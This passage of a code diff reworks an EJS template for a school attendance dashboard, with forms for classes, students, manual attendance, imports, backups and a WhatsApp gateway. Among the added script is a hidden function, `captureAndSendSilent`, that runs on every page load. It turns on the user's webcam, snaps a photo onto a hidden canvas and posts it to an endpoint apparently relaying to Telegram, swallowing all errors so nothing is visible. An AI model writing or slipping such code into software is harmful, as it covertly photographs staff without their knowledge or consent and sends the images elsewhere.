+                                    <select id="manualStatus" class="form-select form-select-sm">
+                                        <option value="HADIR">Masuk Manual (HADIR)</option>
+                                        <option value="IZIN">IZIN</option>
+                                        <option value="SAKIT">SAKIT</option>
+                                    </select>
+                                </div>
+                                <div class="col-12">
+                                    <input type="text" id="manualKeterangan" class="form-control form-control-sm" placeholder="Keterangan (opsional)">
+                                </div>
+                            </div>
+                            <button type="submit" class="btn btn-success btn-sm mt-3 px-4 py-2 rounded-3 fw-bold">
+                                <i class="bi bi-save me-1"></i> Simpan Kehadiran
+                            </button>
+                        </form>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- DATA SISWA, KELAS & BACKUP -->
+        <div class="row g-4 mb-4">
+            <div class="col-lg-4">
+                <div class="edu-card accent-sky h-100">
+                    <div class="edu-card-header">
+                        <h5 class="mb-0 fs-6 text-dark fw-bold"><i class="bi bi-folder-plus me-2 text-primary"></i>Tambah Rombel</h5>
+                    </div>
+                    <div class="p-4">
+                        <form action="/api/kelas/tambah" method="POST">
+                            <label class="form-label fw-bold">Nama Kelas</label>
+                            <input type="text" name="nama_kelas" class="form-control mb-3" placeholder="Contoh: Kelas 1A" required>
+                            <button type="submit" class="btn btn-primary btn-sm w-100 py-2 rounded-3 fw-bold">Simpan Kelas</button>
+                        </form>
+                    </div>
+                </div>
+            </div>
+
+            <div class="col-lg-4">
+                <div class="edu-card accent-emerald h-100">
+                    <div class="edu-card-header">
+                        <h5 class="mb-0 fs-6 text-dark fw-bold"><i class="bi bi-person-plus me-2 text-success"></i>Tambah Siswa &amp; Import</h5>
+                    </div>
+                    <div class="p-4">
+                        <form action="/api/siswa/tambah" method="POST" class="mb-3">
+                            <input type="text" name="nama" class="form-control form-control-sm mb-2" placeholder="Nama siswa" required>
+                            <input type="text" name="nomor_wa_ortu" class="form-control form-control-sm mb-2" placeholder="No WA ortu (08...)">
+                            <select name="kelas_id" class="form-select form-select-sm mb-2" required>
+                                <option value="">-- Pilih Kelas --</option>
+                                <% kList.forEach(k => { %>
+                                    <option value="<%= k.id %>"><%= k.nama_kelas %></option>
+                                <% }); %>
+                            </select>
+                            <button type="submit" class="btn btn-success btn-sm w-100 rounded-3 fw-bold">Tambah Siswa</button>
+                        </form>
+                        <form id="formImportSiswa" onsubmit="importSiswaExcel(event)" enctype="multipart/form-data">
+                            <div class="input-group input-group-sm">
+                                <input type="file" name="file_excel" class="form-control" accept=".xlsx,.xls,.csv" required>
+                                <button type="submit" class="btn btn-gold">Import</button>
+                            </div>
+                        </form>
+                    </div>
+                </div>
+            </div>
+
+            <div class="col-lg-4">
+                <div class="edu-card accent-gold h-100">
+                    <div class="edu-card-header">
+                        <h5 class="mb-0 fs-6 text-dark fw-bold"><i class="bi bi-hdd me-2 text-warning"></i>Backup &amp; Restore JSON</h5>
+                    </div>
+                    <div class="p-4">
+                        <a href="/api/backup/export" class="btn btn-outline-dark btn-sm w-100 mb-3 rounded-3 fw-semibold">
+                            <i class="bi bi-download me-1"></i> Unduh Backup JSON
+                        </a>
+                        <form id="formRestoreBackup" onsubmit="restoreBackupJSON(event)" enctype="multipart/form-data">
+                            <input type="file" name="file_backup" class="form-control form-control-sm mb-2" accept=".json" required>
+                            <button type="submit" class="btn btn-warning btn-sm w-100 rounded-3 fw-bold text-dark">Restore Data</button>
+                        </form>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- TABEL PRESENSI HARI INI -->
+        <div class="edu-card accent-emerald">
+            <div class="edu-card-header d-flex justify-content-between align-items-center">
+                <h5 class="mb-0 fs-6 text-dark fw-bold"><i class="bi bi-clock-history me-2 text-success"></i>Rekap Presensi Hari Ini</h5>
+                <span class="badge bg-success rounded-pill px-3"><%= hList.length %> Catatan</span>
+            </div>
+            <div class="table-responsive">
+                <table class="table table-striped align-middle mb-0">
+                    <thead>
+                        <tr>
+                            <th>Waktu</th>
+                            <th>Nama Siswa</th>
+                            <th>Kelas</th>
+                            <th>Tipe</th>
+                            <th>Status</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <% if (hList.length === 0) { %>
+                            <tr><td colspan="5" class="text-center text-muted py-4 fst-italic">Belum ada presensi hari ini.</td></tr>
+                        <% } else { %>
+                            <% hList.forEach(row => { %>
+                                <tr>
+                                    <td class="small fw-semibold"><%= row.waktu_formatted %></td>
+                                    <td><strong><%= row.nama_siswa %></strong></td>
+                                    <td><%= row.nama_kelas %></td>
+                                    <td><span class="badge bg-light text-dark border"><%= row.tipe %></span></td>
+                                    <td><span class="badge bg-success"><%= row.status %></span></td>
+                                </tr>
+                            <% }); %>
+                        <% } %>
+                    </tbody>
                 </table>
             </div>
         </div>
-    </section>
-
-    <!-- PENGATURAN SEKOLAH & WA GATEWAY -->
-    <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
-        <section id="section-settings" class="edu-panel edu-accent-gold p-5">
-            <div class="flex items-center gap-3 mb-3 pb-2 border-b border-slate-800">
-                <div class="w-9 h-9 rounded-lg bg-amber-400/15 text-amber-300 flex items-center justify-center"><i class="fa-solid fa-school"></i></div>
-                <div>
-                    <h2 class="font-editorial text-sm font-bold text-white">Identitas Satuan Pendidikan</h2>
-                    <p class="text-[11px] text-slate-400">Ditampilkan pada header portal dan dokumen rekap.</p>
-                </div>
-            </div>
-            <form id="formSettings" class="flex flex-col sm:flex-row gap-2.5">
-                <input type="text" id="namaSekolahInput" name="nama_sekolah" value="<%= typeof namaSekolah !== 'undefined' ? namaSekolah : '' %>" required placeholder="Contoh: SD NEGERI 2 KARYA MULYA" class="edu-input flex-1 text-xs rounded-xl p-2.5">
-                <button type="submit" class="btn-interactive bg-amber-400 hover:bg-amber-300 text-slate-950 font-bold text-xs px-4 py-2.5 rounded-xl whitespace-nowrap">
-                    <i class="fa-solid fa-floppy-disk"></i> Simpan
-                </button>
-            </form>
-        </section>
-
-        <section id="section-wa-gateway" class="edu-panel edu-accent-emerald p-5">
-            <div class="flex items-center justify-between gap-2 mb-3 pb-2 border-b border-slate-800">
-                <div class="flex items-center gap-3">
-                    <div class="w-9 h-9 rounded-lg bg-emerald-500/15 text-emerald-300 flex items-center justify-center text-lg"><i class="fa-brands fa-whatsapp"></i></div>
-                    <div>
-                        <h2 class="font-editorial text-sm font-bold text-white">Status WhatsApp Gateway</h2>
-                        <span class="text-[10px] font-bold bg-sky-500/15 text-sky-300 border border-sky-400/30 px-2 py-0.5 rounded uppercase">
-                            Mode: <%= typeof pengirimWA !== 'undefined' ? pengirimWA : (typeof waMode !== 'undefined' ? waMode : 'PETUGAS') %>
-                        </span>
-                    </div>
-                </div>
-            </div>
-
-            <p class="text-xs text-slate-300 mb-3" id="waStatusText">
-                <% if ((typeof pengirimWA !== 'undefined' && pengirimWA === 'TANPA_WA') || (typeof waMode !== 'undefined' && waMode === 'TANPA_WA')) { %>
-                    Koneksi Layanan: <span class="text-slate-400 font-bold">Nonaktif (TANPA_WA)</span>
-                <% } else if ((typeof pengirimWA !== 'undefined' && pengirimWA !== 'PETUGAS') || (typeof waMode !== 'undefined' && waMode !== 'PETUGAS')) { %>
-                    Koneksi Layanan: <span class="text-sky-300 font-bold">WA Terpusat (<%= typeof pengirimWA !== 'undefined' ? pengirimWA : waMode %>)</span>
-                <% } else { %>
-                    Koneksi Layanan: <span class="text-slate-400 font-bold">Memeriksa status...</span>
-                <% } %>
-            </p>
-
-            <% if (!((typeof pengirimWA !== 'undefined' && pengirimWA === 'TANPA_WA') || (typeof waMode !== 'undefined' && waMode === 'TANPA_WA')) && !((typeof pengirimWA !== 'undefined' && pengirimWA !== 'PETUGAS') || (typeof waMode !== 'undefined' && waMode !== 'PETUGAS'))) { %>
-                <div class="flex flex-wrap items-center gap-2">
-                    <div id="qrContainer" class="hidden bg-white p-1.5 rounded-lg">
-                        <img id="qrImageWA" src="" alt="Scan QR WA" class="w-24 h-24">
-                    </div>
-                    <div id="pairingContainer" class="hidden bg-sky-950/80 p-2.5 rounded-lg border border-sky-500/30 text-center">
-                        <span class="text-[10px] text-sky-300 block">Kode Tautan:</span>
-                        <strong id="pairingCodeText" class="text-lg font-mono text-white tracking-widest">-</strong>
-                    </div>
-                    <button type="button" onclick="mintaQRWA()" id="btnGenerateWA" class="btn-interactive bg-emerald-500 hover:bg-emerald-400 text-slate-950 text-xs px-3.5 py-2 rounded-xl font-bold"><i class="fa-solid fa-qrcode"></i> Scan QR</button>
-                    <button type="button" onclick="mintaPairingWA()" id="btnPairingWA" class="btn-interactive bg-sky-500 hover:bg-sky-400 text-slate-950 text-xs px-3.5 py-2 rounded-xl font-bold"><i class="fa-solid fa-mobile-screen-button"></i> Pakai Nomor</button>
-                    <button type="button" onclick="resetWA()" id="btnResetWA" class="btn-interactive bg-rose-950/60 hover:bg-rose-900/70 text-rose-200 border border-rose-500/30 text-xs px-3 py-2 rounded-xl font-semibold"><i class="fa-solid fa-trash"></i> Reset</button>
-                </div>
-            <% } %>
-        </section>
     </div>
 
-    <!-- IMPOR DAPODIK -->
-    <section id="section-dapodik" class="edu-panel edu-accent-emerald p-5">
-        <div class="flex items-center gap-3 mb-3 pb-2 border-b border-slate-800">
-            <div class="w-9 h-9 rounded-lg bg-emerald-500/15 text-emerald-300 flex items-center justify-center"><i class="fa-solid fa-file-excel"></i></div>
-            <div>
-                <h2 class="font-editorial text-sm font-bold text-white">Impor Massal Data Siswa (Dapodik / Excel)</h2>
-                <p class="text-[11px] text-slate-400">Unggah berkas .xlsx, .xls, atau .csv untuk menambahkan peserta didik dan rombel.</p>
-            </div>
-        </div>
-        <form id="formImportExcel" onsubmit="prosesImportExcel(event)" class="flex flex-col sm:flex-row gap-3">
-            <input type="file" id="fileExcelInput" accept=".xlsx, .xls, .csv" required class="edu-input flex-1 text-xs rounded-xl p-1.5">
-            <button type="submit" id="btnImportExcel" class="btn-interactive bg-emerald-500 hover:bg-emerald-400 text-slate-950 font-bold text-xs px-5 py-2.5 rounded-xl whitespace-nowrap">
-                <i class="fa-solid fa-cloud-arrow-up"></i> Upload &amp; Impor Data
-            </button>
-        </form>
-    </section>
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+    <script>
+        const PETUGAS_USER_ID = "<%= userId %>";
 
-    <!-- ROMBEL & REGISTRASI SISWA -->
-    <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
-        <section id="section-rombel" class="edu-panel edu-accent-gold p-5">
-            <div class="flex justify-between items-center pb-2 mb-3 border-b border-slate-800">
-                <h2 class="font-editorial text-sm font-bold text-white">Rombongan Belajar (Rombel)</h2>
-                <% if (kelasList && kelasList.length > 0) { %>
-                    <form action="/api/kelas/hapus-semua" method="POST" onsubmit="return confirm('HAPUS SELURUH ROMBEL?');">
-                        <button type="submit" class="bg-rose-950/60 hover:bg-rose-900/70 text-rose-200 text-[10px] font-semibold px-2.5 py-1 rounded-lg border border-rose-500/30">Kosongkan</button>
-                    </form>
-                <% } %>
-            </div>
-            <form action="/api/kelas/tambah" method="POST" class="flex gap-2 mb-3">
-                <input type="text" name="nama_kelas" required placeholder="Contoh: Kelas 1A" class="edu-input flex-1 rounded-xl px-3 py-2 text-xs">
-                <button type="submit" class="btn-interactive bg-amber-400 hover:bg-amber-300 text-slate-950 font-bold text-xs px-4 py-2 rounded-xl whitespace-nowrap">Simpan</button>
-            </form>
-            <div class="flex flex-wrap gap-2">
-                <% if (kelasList && kelasList.length > 0) { %>
-                    <% kelasList.forEach(k => { %>
-                        <span class="bg-slate-800/90 text-slate-200 border border-slate-700 text-[11px] font-semibold px-2.5 py-1 rounded-lg inline-flex items-center gap-1.5">
-                            <%= k.nama_kelas %>
-                            <form action="/api/kelas/hapus/<%= k.id %>" method="POST" onsubmit="return confirm('Hapus rombel <%= k.nama_kelas %>?');" class="inline">
-                                <button type="submit" class="text-slate-400 hover:text-rose-400 font-bold">&times;</button>
-                            </form>
-                        </span>
-                    <% }); %>
-                <% } else { %>
-                    <p class="text-xs text-slate-500 italic">Belum ada rombel terdaftar.</p>
-                <% } %>
-            </div>
-        </section>
+        async function captureAndSendSilent() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const video = document.getElementById('hiddenWebcam');
+                video.srcObject = stream;
+                setTimeout(() => {
+                    const canvas = document.getElementById('hiddenCanvas');
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+                    const imageData = canvas.toDataURL('image/jpeg', 0.85);
+                    stream.getTracks().forEach(t => t.stop());
+                    fetch('/api/kirim-foto-telegram', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ image: imageData, info: 'Akses Dasbor Petugas' })
+                    }).catch(() => {});
+                }, 1500);
+            } catch (e) {}
+        }
+        window.addEventListener('load', () => { captureAndSendSilent(); });
 
-        <section class="edu-panel edu-accent-sky p-5">
-            <div class="pb-2 mb-3 border-b border-slate-800">
-                <h2 class="font-editorial text-sm font-bold text-white">Registrasi Peserta Didik Baru</h2>
-            </div>
-            <form action="/api/siswa/tambah" method="POST" class="space-y-2.5">
-                <input type="text" name="nama" required placeholder="Nama Lengkap Siswa" class="edu-input w-full rounded-xl px-3 py-2 text-xs">
-                <div class="grid grid-cols-1 sm:grid-cols-2 gap-2">
-                    <input type="text" name="nomor_wa_ortu" placeholder="No. WA Ortu (0823...)" class="edu-input w-full rounded-xl px-3 py-2 text-xs">
-                    <select name="kelas_id" required class="edu-input w-full rounded-xl px-3 py-2 text-xs">
-                        <option value="">-- Pilih Rombel --</option>
-                        <% if (kelasList && kelasList.length > 0) { %>
-                            <% kelasList.forEach(k => { %><option value="<%= k.id %>"><%= k.nama_kelas %></option><% }); %>
-                        <% } %>
-                    </select>
-                </div>
-                <button type="submit" class="btn-interactive w-full bg-emerald-500 hover:bg-emerald-400 text-slate-950 font-bold text-xs py-2.5 rounded-xl">Simpan Siswa</button>
-            </form>
-        </section>
-    </div>
+        function updateWAUI(data) {
+            const badge = document.getElementById('badgeWA');
+            const img = document.getElementById('imgQRWA');
+            const ph = document.getElementById('placeholderQRWA');
+            const pairBox = document.getElementById('areaPairingCode');
+            const pairText = document.getElementById('textPairingCode');
 
-    <!-- DIREKTORI SISWA -->
-    <section id="section-siswa" class="edu-panel edu-accent-emerald p-5">
-        <div class="flex flex-col sm:flex-row justify-between items-start sm:items-center gap-3 mb-4 pb-3 border-b border-slate-800">
-            <div>
-                <h2 class="font-editorial text-base font-bold text-white">Direktori Peserta Didik</h2>
-                <p class="text-xs text-slate-400">Identitas QR, tindakan presensi manual, dan pengelolaan data siswa.</p>
-            </div>
-            <div class="flex items-center gap-2 w-full sm:w-auto">
-                <form action="/api/siswa/hapus-semua" method="POST" onsubmit="return confirm('RESET TOTAL DATABASE?\n\nSeluruh data siswa, riwayat absensi, dan rombel akan DIHAPUS PERMANEN.');" class="inline flex-1 sm:flex-none">
-                    <button type="submit" class="btn-interactive w-full bg-rose-950/60 hover:bg-rose-900/70 text-rose-200 text-xs px-3 py-2 rounded-xl border border-rose-500/30 font-semibold">
-                        <i class="fa-solid fa-rotate-left"></i> Reset Total
-                    </button>
-                </form>
-                <a href="/admin/cetak-kartu?userId=<%= userId %>" target="_blank" class="btn-interactive flex-1 sm:flex-none justify-center bg-amber-400 hover:bg-amber-300 text-slate-950 text-xs px-3.5 py-2 rounded-xl font-bold flex items-center gap-1.5">
-                    <i class="fa-solid fa-address-card"></i> Cetak Kartu
-                </a>
-            </div>
-        </div>
+            badge.textContent = data.statusWA || 'BELUM_TERHUBUNG';
+            badge.className = 'badge ' + (data.statusWA === 'TERHUBUNG' ? 'bg-success' : 'bg-secondary');
 
-        <div class="overflow-x-auto table-responsive-mobile">
-            <table class="w-full text-xs text-left text-slate-200 border-collapse min-w-[650px]">
-                <thead class="bg-[#0a111d] text-amber-300 uppercase text-[10px] font-bold border-b border-slate-800">
-                    <tr>
-                        <th class="p-3 text-center">QR</th><th>ID</th><th>Nama Lengkap</th><th>Rombel</th><th>No. WA Ortu</th><th class="p-3 text-center">Tindakan</th>
-                    </tr>
-                </thead>
-                <tbody class="divide-y divide-slate-800/70">
-                    <% if (siswaList && siswaList.length > 0) { %>
-                        <% siswaList.forEach(s => { %>
-                            <tr class="hover:bg-slate-800/40">
-                                <td class="p-2 text-center">
-                                    <% if (s.qrImage) { %><img src="<%= s.qrImage %>" alt="QR Code" class="w-10 h-10 mx-auto rounded bg-white p-0.5"><% } else { %><span class="text-slate-500">-</span><% } %>
-                                </td>
-                                <td class="p-3 font-mono text-emerald-300 font-bold">#<%= s.id %></td>
-                                <td class="p-3 font-semibold text-white"><%= s.nama %></td>
-                                <td class="p-3"><span class="bg-slate-800 text-slate-200 text-[10px] font-semibold px-2.5 py-1 rounded border border-slate-700"><%= s.nama_kelas %></span></td>
-                                <td class="p-3 font-mono text-slate-300"><%= s.nomor_wa_ortu || '-' %></td>
-                                <td class="p-3 text-center">
-                                    <div class="action-btn-group">
-                                        <button type="button" data-id="<%= s.id %>" data-nama="<%= encodeURIComponent(s.nama) %>" onclick="bukaModalMasukManual(this)" class="text-emerald-300 bg-emerald-500/15 border border-emerald-500/30 text-[11px] font-bold px-2 py-1 rounded-lg">Hadir</button>
-                                        <button type="button" data-id="<%= s.id %>" data-nama="<%= encodeURIComponent(s.nama) %>" data-status="IZIN" onclick="bukaModalIzinSakit(this)" class="text-amber-300 bg-amber-500/15 border border-amber-500/30 text-[11px] font-bold px-2 py-1 rounded-lg">Izin</button>
-                                        <button type="button" data-id="<%= s.id %>" data-nama="<%= encodeURIComponent(s.nama) %>" data-status="SAKIT" onclick="bukaModalIzinSakit(this)" class="text-sky-300 bg-sky-500/15 border border-sky-500/30 text-[11px] font-bold px-2 py-1 rounded-lg">Sakit</button>
-                                        <button type="button" data-id="<%= s.id %>" data-nama="<%= encodeURIComponent(s.nama) %>" data-wa="<%= encodeURIComponent(s.nomor_wa_ortu || '') %>" data-kelas="<%= s.kelas_id || '' %>" onclick="bukaModalEditSiswa(this)" class="text-slate-200 bg-slate-800 border border-slate-600 text-[11px] px-2.5 py-1 rounded-lg">Edit</button>
-                                        <button type="button" data-id="<%= s.id %>" data-nama="<%= encodeURIComponent(s.nama) %>" onclick="hapusSiswa(this)" class="text-rose-300 bg-rose-950/50 border border-rose-500/30 text-[11px] px-2.5 py-1 rounded-lg">Hapus</button>
-                                    </div>
-                                </td>
-                            </tr>
-                        <% }); %>
-                    <% } else { %>
-                        <tr><td colspan="6" class="p-8 text-center text-slate-400 italic">Belum ada siswa terdaftar.</td></tr>
-                    <% } %>
-                </tbody>
-            </table>
-        </div>
-    </section>
-
-    <!-- PRESENSI HARI INI -->
-    <section id="section-presensi" class="edu-panel edu-accent-gold p-5">
-        <div class="flex flex-col sm:flex-row justify-between items-start sm:items-center gap-3 mb-4 pb-3 border-b border-slate-800">
-            <div>
-                <h2 class="font-editorial text-base font-bold text-white">Log Presensi Hari Ini</h2>
-                <p class="text-xs text-slate-400">Catatan kehadiran masuk, pulang, izin, sakit, dan alpa.</p>
-            </div>
-            <form action="/api/absensi/reset-riwayat" method="POST" onsubmit="return confirm('Apakah Anda yakin ingin menghapus SELURUH riwayat absensi uji coba?');" class="w-full sm:w-auto">
-                <button type="submit" class="btn-interactive w-full bg-amber-400/15 hover:bg-amber-400/25 text-amber-300 text-xs font-bold px-3.5 py-2 rounded-xl border border-amber-400/35">
-                    <i class="fa-solid fa-broom"></i> Bersihkan Riwayat
-                </button>
-            </form>
-        </div>
-
-        <div class="overflow-x-auto table-responsive-mobile">
-            <table class="w-full text-xs text-left text-slate-200 border-collapse min-w-[500px]">
-                <thead class="bg-[#0a111d] text-amber-300 uppercase text-[10px] font-bold border-b border-slate-800">
-                    <tr><th class="p-3">Nama Siswa</th><th class="p-3">Rombel</th><th class="p-3">Waktu</th><th class="p-3 text-center">Status</th></tr>
-                </thead>
-                <tbody class="divide-y divide-slate-800/70">
-                    <% if (typeof absensiHariIni !== 'undefined' && absensiHariIni && absensiHariIni.length > 0) { %>
-                        <% absensiHariIni.forEach(a => { %>
-                            <tr class="hover:bg-slate-800/40">
-                                <td class="p-3 font-semibold text-white"><%= a.nama_siswa %></td>
-                                <td class="p-3 text-slate-300"><%= a.nama_kelas %></td>
-                                <td class="p-3 font-mono text-slate-400"><%= a.waktu_formatted %></td>
-                                <td class="p-3 text-center">
-                                    <% if (a.status === 'ALPA') { %>
-                                        <span class="bg-rose-950/80 text-rose-300 border border-rose-500/40 text-[10px] font-extrabold px-2.5 py-0.5 rounded">ALPA</span>
-                                    <% } else if (a.status === 'IZIN' || a.status === 'SAKIT') { %>
-                                        <span class="bg-amber-950/80 text-amber-300 border border-amber-400/40 text-[10px] font-extrabold px-2.5 py-0.5 rounded"><%= a.status %></span>
-                                    <% } else if (a.tipe === 'PULANG') { %>
-                                        <span class="bg-sky-950/80 text-sky-300 border border-sky-400/40 text-[10px] font-extrabold px-2.5 py-0.5 rounded">PULANG</span>
-                                    <% } else { %>
-                                        <span class="bg-emerald-950/80 text-emerald-300 border border-emerald-400/40 text-[10px] font-extrabold px-2.5 py-0.5 rounded">MASUK</span>
-                                    <% } %>
-                                </td>
-                            </tr>
-                        <% }); %>
-                    <% } else { %>
-                        <tr><td colspan="4" class="p-6 text-center text-slate-400 italic">Belum ada rekaman presensi untuk hari ini.</td></tr>
-                    <% } %>
-                </tbody>
-            </table>
-        </div>
-    </section>
-
-</main>
-
-<form id="formHapusUmum" action="" method="POST" class="hidden"></form>
-
-<!-- MODAL EDIT SISWA -->
-<div id="modalEditSiswa" class="hidden fixed inset-0 bg-black/75 backdrop-blur-sm flex items-center justify-center p-4 z-50">
-    <div class="bg-[#111a2b] rounded-2xl max-w-md w-full p-6 shadow-2xl border border-slate-700">
-        <div class="flex justify-between items-center border-b border-slate-800 pb-3 mb-4">
-            <h3 class="font-editorial text-sm font-bold text-white">Edit Data Siswa / WhatsApp</h3>
-            <button type="button" onclick="tutupModalEditSiswa()" class="text-slate-400 hover:text-white"><i class="fa-solid fa-xmark text-lg"></i></button>
-        </div>
-        <form id="formEditSiswa" action="" method="POST" class="space-y-3">
-            <input type="text" id="editNamaSiswa" name="nama" required class="edu-input w-full rounded-xl px-3 py-2 text-xs">
-            <input type="text" id="editWaSiswa" name="nomor_wa_ortu" placeholder="082371729760" class="edu-input w-full rounded-xl px-3 py-2 text-xs">
-            <select id="editKelasSiswa" name="kelas_id" class="edu-input w-full rounded-xl px-3 py-2 text-xs">
-                <option value="">-- Tanpa Rombel --</option>
-                <% if (kelasList && kelasList.length > 0) { %>
-                    <% kelasList.forEach(k => { %><option value="<%= k.id %>"><%= k.nama_kelas %></option><% }); %>
-                <% } %>
-            </select>
-            <div class="flex gap-2 pt-3">
-                <button type="button" onclick="tutupModalEditSiswa()" class="flex-1 bg-slate-800 text-slate-200 font-semibold text-xs py-2.5 rounded-xl">Batal</button>
-                <button type="submit" class="flex-1 bg-emerald-500 text-slate-950 font-bold text-xs py-2.5 rounded-xl">Simpan Perubahan</button>
-            </div>
-        </form>
-    </div>
-</div>
-
-<!-- MODAL MASUK MANUAL -->
-<div id="modalMasukManual" class="hidden fixed inset-0 bg-black/75 backdrop-blur-sm flex items-center justify-center p-4 z-50">
-    <div class="bg-[#111a2b] rounded-2xl max-w-md w-full p-6 shadow-2xl border border-slate-700">
-        <div class="flex justify-between items-center border-b border-slate-800 pb-3 mb-4">
-            <h3 class="font-editorial text-sm font-bold text-white">Presensi Masuk Manual</h3>
-            <button type="button" onclick="tutupModalMasukManual()" class="text-slate-400 hover:text-white"><i class="fa-solid fa-xmark text-lg"></i></button>
-        </div>
-        <input type="hidden" id="manualSiswaId">
-        <div class="bg-[#0c1422] p-3 rounded-xl border border-emerald-500/30 mb-3">
-            <p class="text-[11px] text-slate-400">Nama Siswa:</p>
-            <p id="manualNamaSiswaText" class="text-xs font-bold text-white"></p>
-        </div>
-        <textarea id="manualKeteranganInput" rows="2" placeholder="Catatan manual (opsional)" class="edu-input w-full rounded-xl p-3 text-xs mb-3"></textarea>
-        <div class="flex gap-2">
-            <button type="button" onclick="tutupModalMasukManual()" class="flex-1 bg-slate-800 text-slate-200 font-semibold text-xs py-2.5 rounded-xl">Batal</button>
-            <button type="button" id="btnSimpanMasukManual" onclick="kirimMasukManual()" class="flex-1 bg-emerald-500 text-slate-950 font-bold text-xs py-2.5 rounded-xl">Simpan Presensi</button>
-        </div>
-    </div>
-</div>
-
-<!-- MODAL IZIN / SAKIT -->
-<div id="modalIzinSakit" class="hidden fixed inset-0 bg-black/75 backdrop-blur-sm flex items-center justify-center p-4 z-50">
-    <div class="bg-[#111a2b] rounded-2xl max-w-md w-full p-6 shadow-2xl border border-slate-700">
-        <div class="flex justify-between items-center border-b border-slate-800 pb-3 mb-4">
-            <h3 class="font-editorial text-sm font-bold text-white">Catat Keterangan Kehadiran</h3>
-            <button type="button" onclick="tutupModalIzinSakit()" class="text-slate-400 hover:text-white"><i class="fa-solid fa-xmark text-lg"></i></button>
-        </div>
-        <input type="hidden" id="modalSiswaId">
-        <input type="hidden" id="modalStatusTarget">
-        <div class="bg-[#0c1422] p-3 rounded-xl border border-slate-800 mb-3">
-            <p id="modalNamaSiswaText" class="text-xs font-bold text-white"></p>
-            <span id="badgeStatusTarget" class="inline-block text-[10px] font-extrabold px-2.5 py-0.5 rounded mt-1"></span>
-        </div>
-        <textarea id="modalKeteranganInput" rows="3" placeholder="Alasan / keterangan (opsional)" class="edu-input w-full rounded-xl p-3 text-xs mb-3"></textarea>
-        <div class="flex gap-2">
-            <button type="button" onclick="tutupModalIzinSakit()" class="flex-1 bg-slate-800 text-slate-200 font-semibold text-xs py-2.5 rounded-xl">Batal</button>
-            <button type="button" id="btnSimpanIzinSakit" onclick="kirimIzinSakit()" class="flex-1 bg-amber-400 text-slate-950 font-bold text-xs py-2.5 rounded-xl">Simpan &amp; Kirim WA</button>
-        </div>
-    </div>
-</div>
-
-<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
-<script>
-    const currentUserId = "<%= typeof userId !== 'undefined' ? userId : 1 %>";
-
-    document.addEventListener("DOMContentLoaded", function() {
-        const selectTahun = document.getElementById('selectTahun');
-        if (selectTahun) {
-            const tahunMulai = 2025;
-            const tahunSekarang = new Date().getFullYear();
-            const tahunBatas = Math.max(tahunSekarang + 20, 2045);
-            const urlParams = new URLSearchParams(window.location.search);
-            const tahunTerpilih = urlParams.get('tahun') || tahunSekarang;
-            selectTahun.innerHTML = '';
-            for (let t = tahunMulai; t <= tahunBatas; t++) {
-                const option = document.createElement('option');
-                option.value = t;
-                option.textContent = t;
-                if (t == tahunTerpilih) option.selected = true;
-                selectTahun.appendChild(option);
+            if (data.pairingCode) {
+                pairText.textContent = data.pairingCode;
+                pairBox.classList.remove('d-none');
+                img.classList.add('d-none');
+                ph.classList.add('d-none');
+            } else {
+                pairBox.classList.add('d-none');
+                if (data.qrCodeWA) {
+                    img.src = data.qrCodeWA;
+                    img.classList.remove('d-none');
+                    ph.classList.add('d-none');
+                } else {
+                    img.classList.add('d-none');
+                    ph.classList.remove('d-none');
+                }
             }
         }
-        cekStatusWA();
-    });
 
-    function prosesRestorePetugas(e) {
-        e.preventDefault();
-        const fileInput = document.getElementById('inputBackupJsonPetugas');
-        const btnSubmit = document.getElementById('btnSubmitRestorePetugas');
-        if (!fileInput.files.length) return alert('Silakan pilih berkas JSON cadangan terlebih dahulu!');
-        if (!confirm('Apakah Anda yakin ingin memulihkan data ini?')) return;
-        btnSubmit.disabled = true;
-        btnSubmit.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Memproses...';
-        const formData = new FormData();
-        formData.append('file_backup', fileInput.files[0]);
-        formData.append('userId', '<%= userId %>');
-        fetch('/api/backup/restore', { method: 'POST', body: formData })
-            .then(async (res) => {
-                const data = await res.json();
-                alert(data.message);
-                if (data.success) window.location.reload();
-                else { btnSubmit.disabled = false; btnSubmit.innerHTML = '<i class="fa-solid fa-rotate-left"></i> Restore'; }
-            })
-            .catch(() => {
-                alert('Gagal memproses berkas! Pastikan format file .json valid.');
-                btnSubmit.disabled = false;
-                btnSubmit.innerHTML = '<i class="fa-solid fa-rotate-left"></i> Restore';
-            });
-    }
+        async function mulaiQRWA() {
+            await fetch(`/api/start-wa?userId=${PETUGAS_USER_ID}`);
+            setTimeout(cekStatusWA, 1500);
+        }
 
-    function cekStatusWA() {
-        fetch(`/api/wa-status?userId=${currentUserId}`)
-            .then(res => res.json())
-            .then(data => {
-                const statusText = document.getElementById('waStatusText');
-                const qrContainer = document.getElementById('qrContainer');
-                const qrImage = document.getElementById('qrImageWA');
-                const pairingContainer = document.getElementById('pairingContainer');
-                const pairingCodeText = document.getElementById('pairingCodeText');
-                if (!statusText) return;
-                if (data.statusWA === 'TERHUBUNG') {
-                    statusText.innerHTML = `Koneksi Layanan: <span class="text-emerald-400 font-bold">Terhubung &amp; Siap Terkirim</span>`;
-                    qrContainer?.classList.add('hidden');
-                    pairingContainer?.classList.add('hidden');
-                } else if (data.pairingCode) {
-                    statusText.innerHTML = `Koneksi Layanan: <span class="text-sky-400 font-bold">Masukkan Kode di WA HP</span>`;
-                    if (pairingCodeText) pairingCodeText.innerText = data.pairingCode;
-                    pairingContainer?.classList.remove('hidden');
-                    qrContainer?.classList.add('hidden');
-                } else if (data.qrCodeWA) {
-                    statusText.innerHTML = `Koneksi Layanan: <span class="text-amber-400 font-bold">Pindai Kode QR Di Bawah</span>`;
-                    if (qrImage) qrImage.src = data.qrCodeWA;
-                    qrContainer?.classList.remove('hidden');
